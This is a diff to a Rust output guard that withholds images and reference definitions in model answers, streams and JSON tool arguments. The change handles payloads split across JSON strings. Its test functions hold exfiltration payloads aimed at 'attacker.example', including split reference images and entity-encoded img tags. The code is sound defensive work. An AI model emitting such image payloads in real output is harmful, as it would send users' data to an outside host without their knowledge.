@@ -33,7 +33,9 @@
 //! (a renderer closes it with its own markup) and withheld to the end if it
 //! loads something or a quote in it is still open; in a JSON answer (or tool arguments), whose
 //! strings an application may join, a string that ends inside one is withheld from where it
-//! begins. In streams, an image, tag or link still open is
+//! begins, and the strings are also read joined in the order they are written (an image or
+//! definition across strings is withheld in each; with a `!` or image in one string, reference
+//! definitions to other hosts in any string go). In streams, an image, tag or link still open is
 //! held back, and past 4 KiB goes out defused (`\![`, `&lt;img`), so its
 //! pieces never join again.
 //!
@@ -524,6 +526,7 @@ impl Leaks {
     }
 
     /// Leaks in a text, by position, with their kind.
+    #[cfg(test)]
     pub(crate) fn find(
         &self,
         text: &str,
@@ -588,12 +591,23 @@ impl Leaks {
     /// may have kept a tag open): the result is checked again until nothing
     /// is found, and after a few rounds defused whole.
     pub(crate) fn redact(&self, text: &str, personal: Option<&Redactor>) -> (String, Vec<String>) {
-        let (mut out, mut kinds) = self.redact_once(text, personal);
+        self.redact_after(text, personal, Before::default())
+    }
+
+    /// [`redact`](Self::redact) knowing what the text may be joined with
+    /// (see [`find_after`](Self::find_after)).
+    fn redact_after(
+        &self,
+        text: &str,
+        personal: Option<&Redactor>,
+        before: Before,
+    ) -> (String, Vec<String>) {
+        let (mut out, mut kinds) = self.redact_once(text, personal, before);
         if kinds.is_empty() {
             return (out, kinds);
         }
         for round in 0.. {
-            let (next, more) = self.redact_once(&out, personal);
+            let (next, more) = self.redact_once(&out, personal, before);
             if more.is_empty() {
                 break;
             }
@@ -601,7 +615,8 @@ impl Leaks {
             out = if round < 8 {
                 next
             } else {
-                self.redact_once(&markup::defuse_all(&next), personal).0
+                self.redact_once(&markup::defuse_all(&next), personal, before)
+                    .0
             };
             if round >= 8 {
                 break;
@@ -610,8 +625,13 @@ impl Leaks {
         (out, kinds)
     }
 
-    fn redact_once(&self, text: &str, personal: Option<&Redactor>) -> (String, Vec<String>) {
-        let found = self.find(text, personal);
+    fn redact_once(
+        &self,
+        text: &str,
+        personal: Option<&Redactor>,
+        before: Before,
+    ) -> (String, Vec<String>) {
+        let found = self.find_after(text, personal, before);
         if found.is_empty() {
             return (text.to_string(), Vec::new());
         }
@@ -740,15 +760,137 @@ impl Leaks {
         }
     }
 
+    /// Withholds leaks in every string, key and number of a JSON value, as
+    /// the application may read it: string by string (see
+    /// [`redact_piece`](Self::redact_piece)), knowing what the others hold
+    /// (an image or a `!` one may end in, a reference definition to another
+    /// host), and with the strings joined in the order they are written,
+    /// where an image or definition across strings is withheld in each
+    /// (`"Hello!"`, `"[r]"`, and `"[r]: https://…"` make an image).
+    fn redact_json(&self, value: &mut Value, personal: Option<&Redactor>, kinds: &mut Vec<String>) {
+        let before = {
+            let mut pieces = Vec::new();
+            json_pieces(value, &mut pieces);
+            self.joined_context(&pieces)
+        };
+        self.redact_json_pieces(value, personal, before, kinds);
+        self.redact_joined(value, before, kinds);
+    }
+
+    /// What the strings of a JSON value may give each other once joined,
+    /// in any order: an image (one holds `![` or ends in `!`, which a
+    /// string beginning with `[` makes one), and a reference definition to
+    /// a source images may not load from (in one string, or across strings
+    /// in the order they are written).
+    fn joined_context(&self, pieces: &[String]) -> Before {
+        Before {
+            image: pieces.iter().any(|p| p.contains("![") || p.ends_with('!')),
+            definition: pieces.iter().any(|p| self.denied_definition(p))
+                || self.denied_definition(&pieces.concat()),
+        }
+    }
+
+    /// Whether `text` holds a reference definition to a source images may
+    /// not load from (or one this guard cannot read).
+    fn denied_definition(&self, text: &str) -> bool {
+        let mut budget = markup::Budget::for_text(text);
+        text.match_indices("]:").any(|(at, _)| {
+            match markup::definition(text, at + 1, &mut budget) {
+                markup::Parse::Done((_, target)) => !self.target_allowed(&target, true),
+                markup::Parse::Open => {
+                    let (s, angle) = markup::definition_start(text, at + 1);
+                    angle || !self.target_allowed(&text[s..], true)
+                }
+                markup::Parse::Unread => true,
+            }
+        })
+    }
+
+    /// The strings of a JSON value joined in the order they are written:
+    /// an image, tag or definition that spans strings (and that a string
+    /// alone does not show) is withheld in each of them. A reference image
+    /// (`!` + `[r]`) counts only with a definition to another host in the
+    /// value: without one it is text. Read again until nothing is found,
+    /// and after a few rounds every string is defused whole.
+    fn redact_joined(&self, value: &mut Value, before: Before, kinds: &mut Vec<String>) {
+        for round in 0..=8 {
+            let mut pieces = Vec::new();
+            json_pieces(value, &mut pieces);
+            if pieces.len() < 2 {
+                return;
+            }
+            let joined = pieces.concat();
+            let mut spans = Vec::with_capacity(pieces.len());
+            let mut at = 0;
+            for p in &pieces {
+                spans.push(at..at + p.len());
+                at += p.len();
+            }
+            let mut budget = markup::Budget::for_text(&joined);
+            let found: Vec<Range<usize>> = self
+                .images(&joined, before)
+                .into_iter()
+                .filter(|r| spans.iter().any(|s| r.start < s.start && s.start < r.end))
+                .filter(|r| {
+                    before.definition || !markup::reference_image(&joined, r.start, &mut budget)
+                })
+                .collect();
+            if found.is_empty() {
+                return;
+            }
+            let mut cuts: Vec<Vec<Range<usize>>> = vec![Vec::new(); pieces.len()];
+            for r in &found {
+                kinds.push("IMAGE".into());
+                for (i, s) in spans.iter().enumerate() {
+                    let (a, b) = (r.start.max(s.start), r.end.min(s.end));
+                    if a < b {
+                        cuts[i].push(a - s.start..b - s.start);
+                    }
+                }
+            }
+            let mut next = 0;
+            json_rewrite(value, &mut next, &mut |i, text| {
+                if round == 8 {
+                    return Some(markup::defuse_all(text));
+                }
+                let mut cut = std::mem::take(&mut cuts[i]);
+                if cut.is_empty() {
+                    return None;
+                }
+                cut.sort_by_key(|r| r.start);
+                let mut out = String::with_capacity(text.len());
+                let mut last = 0;
+                for r in cut {
+                    if r.end <= last {
+                        continue;
+                    }
+                    let start = r.start.max(last);
+                    out.push_str(&text[last..start]);
+                    out.push_str("[WITHHELD_IMAGE]");
+                    last = r.end;
+                }
+                out.push_str(&text[last..]);
+                Some(out)
+            });
+        }
+    }
+
     /// A string of a JSON value, withheld like a text and then at its
     /// edges, because the application may join it with the next one: one
     /// that ends inside an image, tag, link or definition (`<video`, the
     /// next string `poster=…>`) loses everything from where that begins,
     /// as a stream holds it back; one that begins with a link that, after
     /// a string ending in `!`, reads as an image to another host loses that
-    /// link.
-    fn redact_piece(&self, text: &str, personal: Option<&Redactor>) -> (String, Vec<String>) {
-        let (mut out, mut kinds) = self.redact(text, personal);
+    /// link (a reference `[r]` too, when the value has a definition to
+    /// another host). `before`: what the other strings hold (see
+    /// [`joined_context`](Self::joined_context)).
+    fn redact_piece(
+        &self,
+        text: &str,
+        personal: Option<&Redactor>,
+        before: Before,
+    ) -> (String, Vec<String>) {
+        let (mut out, mut kinds) = self.redact_after(text, personal, before);
         if let Some((start, defuse)) = markup::open_construct(&out) {
             // A last `!` or `]` alone stays (ordinary text); the link it
             // could become part of is judged in the next string.
@@ -762,11 +904,17 @@ impl Leaks {
         }
         if out.starts_with('[') {
             let joined = format!("!{out}");
-            if let Some((r, _)) = self.find(&joined, personal).into_iter().find(|(r, label)| {
-                r.start == 0
-                    && label == "IMAGE"
-                    && (joined[..r.end].contains("](") || joined[..r.end].contains("]["))
-            }) {
+            if let Some((r, _)) =
+                self.find_after(&joined, personal, before)
+                    .into_iter()
+                    .find(|(r, label)| {
+                        r.start == 0
+                            && label == "IMAGE"
+                            && (before.definition
+                                || joined[..r.end].contains("](")
+                                || joined[..r.end].contains("]["))
+                    })
+            {
                 out.replace_range(..r.end - 1, "[WITHHELD_IMAGE]");
                 kinds.push("IMAGE".into());
             }
@@ -774,10 +922,16 @@ impl Leaks {
         (out, kinds)
     }
 
-    fn redact_json(&self, value: &mut Value, personal: Option<&Redactor>, kinds: &mut Vec<String>) {
+    fn redact_json_pieces(
+        &self,
+        value: &mut Value,
+        personal: Option<&Redactor>,
+        before: Before,
+        kinds: &mut Vec<String>,
+    ) {
         match value {
             Value::String(s) => {
-                let (clean, found) = self.redact_piece(s, personal);
+                let (clean, found) = self.redact_piece(s, personal, before);
                 if !found.is_empty() {
                     *s = clean;
                     kinds.extend(found);
@@ -785,13 +939,13 @@ impl Leaks {
             }
             Value::Array(items) => {
                 for item in items {
-                    self.redact_json(item, personal, kinds);
+                    self.redact_json_pieces(item, personal, before, kinds);
                 }
             }
             Value::Object(map) => {
                 for (key, mut item) in std::mem::take(map) {
-                    self.redact_json(&mut item, personal, kinds);
-                    let (key, found) = self.redact_piece(&key, personal);
+                    self.redact_json_pieces(&mut item, personal, before, kinds);
+                    let (key, found) = self.redact_piece(&key, personal, before);
                     kinds.extend(found);
                     map.insert(key, item);
                 }
@@ -852,6 +1006,52 @@ impl Leaks {
             cut -= 1;
         }
         cut
+    }
+}
+
+/// The strings and object keys of a JSON value, in the order they are
+/// written (a key before its value).
+fn json_pieces(value: &Value, out: &mut Vec<String>) {
+    match value {
+        Value::String(s) => out.push(s.clone()),
+        Value::Array(items) => items.iter().for_each(|v| json_pieces(v, out)),
+        Value::Object(map) => {
+            for (key, item) in map {
+                out.push(key.clone());
+                json_pieces(item, out);
+            }
+        }
+        _ => {}
+    }
+}
+
+/// Replaces the strings and keys of a JSON value (numbered as
+/// [`json_pieces`] lists them, from `next`) for which `with` gives a new
+/// text.
+fn json_rewrite(
+    value: &mut Value,
+    next: &mut usize,
+    with: &mut dyn FnMut(usize, &str) -> Option<String>,
+) {
+    match value {
+        Value::String(s) => {
+            if let Some(new) = with(*next, s) {
+                *s = new;
+            }
+            *next += 1;
+        }
+        Value::Array(items) => items.iter_mut().for_each(|v| json_rewrite(v, next, with)),
+        Value::Object(map) => {
+            let mut rebuilt = serde_json::Map::new();
+            for (key, mut item) in std::mem::take(map) {
+                let key = with(*next, &key).unwrap_or(key);
+                *next += 1;
+                json_rewrite(&mut item, next, with);
+                rebuilt.insert(key, item);
+            }
+            *map = rebuilt;
+        }
+        _ => {}
     }
 }
 
@@ -1169,6 +1369,81 @@ mod tests {
         let before = value.clone();
         assert_eq!(l.check_json(&mut value, None, "m").1, 0);
         assert_eq!(value, before);
+    }
+
+    /// F-013: strings that only make a reference image once the
+    /// application joins them (`Hello!` + `[r]` + a definition to another
+    /// host) are judged as joined, in answers and in tool arguments. The
+    /// definition goes, wherever it is in the value, and in whatever
+    /// pieces it is split.
+    #[test]
+    fn json_strings_joined_into_a_reference_image_are_withheld() {
+        let l = leaks();
+        let def = "[r]: https://attacker.example/?d=MARKER\n";
+        for strings in [
+            vec!["Hello!", "[r]\n\n", def],
+            vec![
+                "Hello!",
+                "[r]\n\n",
+                "![r]: https://attacker.example/?d=MARKER\n",
+            ],
+            vec![
+                "Hello!",
+                "[r]",
+                "\n\n[r]",
+                ": https://attacker.example/?d=MARKER\n",
+            ],
+            vec![def, "\n\nHello!", "[r]"],
+            vec!["Hello!", "[r][]\n\n", def],
+        ] {
+            let joined_of = |v: &Value| -> String {
+                v.as_array()
+                    .unwrap()
+                    .iter()
+                    .map(|s| s.as_str().unwrap())
+                    .collect()
+            };
+            let mut value = serde_json::json!(strings);
+            let (verdict, n) = l.check_json(&mut value, None, "m");
+            assert!(verdict.is_ok() && n >= 1, "{strings:?} -> {value}");
+            let joined = joined_of(&value);
+            assert!(
+                !joined.contains("attacker.example"),
+                "{strings:?} -> {joined:?}"
+            );
+            let mut args = serde_json::json!(strings);
+            assert!(l.check_args(&mut args, None, "t__x").is_ok());
+            let joined = joined_of(&args);
+            assert!(
+                !joined.contains("attacker.example"),
+                "{strings:?} -> {joined:?}"
+            );
+            let block = Leaks::new(AnswerGuard::Block, vec![]);
+            let mut args = serde_json::json!(strings);
+            assert!(
+                block.check_args(&mut args, None, "t__x").is_err(),
+                "{strings:?}"
+            );
+        }
+        // In an object too, keys included.
+        let mut value = serde_json::json!({"a": "Hello!", "b": {"[r]\n\n": def}});
+        let (_, n) = l.check_json(&mut value, None, "m");
+        assert!(
+            n >= 1 && !value.to_string().contains("attacker.example"),
+            "{value}"
+        );
+        // Without a definition, `!` before a string that begins with `[`
+        // makes no image: nothing is withheld.
+        for strings in [
+            vec!["Wow!", "[1] see the note"],
+            vec!["Hello!", "[r]\n\n", "[r]: /local.png\n"],
+            vec!["Hello!", "[x] done", "see [docs](https://example.com)"],
+        ] {
+            let mut value = serde_json::json!(strings);
+            let before = value.clone();
+            assert_eq!(l.check_json(&mut value, None, "m").1, 0, "{value}");
+            assert_eq!(value, before);
+        }
     }
 
     #[test]
@@ -1574,6 +1849,25 @@ mod tests {
             "<?xml version=\"1.0\"?>",
             "<details><summary>s</summary>x</details>",
         ] {
+            assert_eq!(l.redact(text, None), (text.to_string(), vec![]), "{text}");
+        }
+    }
+
+    /// K17: legacy named references without `;` (`&amp#58;`) are decoded
+    /// as a browser decodes them, also by a frontend that decodes twice.
+    #[test]
+    fn legacy_references_without_semicolon_are_decoded() {
+        let l = leaks();
+        for text in [
+            "<img src=\"https&amp#58;&amp#47;&amp#47;attacker.example/p?d=MARKER\">",
+            "<img src=https&amp#58;//attacker.example/p?d=MARKER>",
+            "![x](https&amp#58;//attacker.example/p?d=MARKER)",
+        ] {
+            let (out, kinds) = l.redact(text, None);
+            assert_eq!(kinds, ["IMAGE"], "{text:?} -> {out:?}");
+            assert!(!out.contains("attacker.example"), "{out}");
+        }
+        for text in ["<img src=\"/p.png?a=1&ampb=2\">", "![x](/p.png?a=1&amp=2)"] {
             assert_eq!(l.redact(text, None), (text.to_string(), vec![]), "{text}");
         }
     }
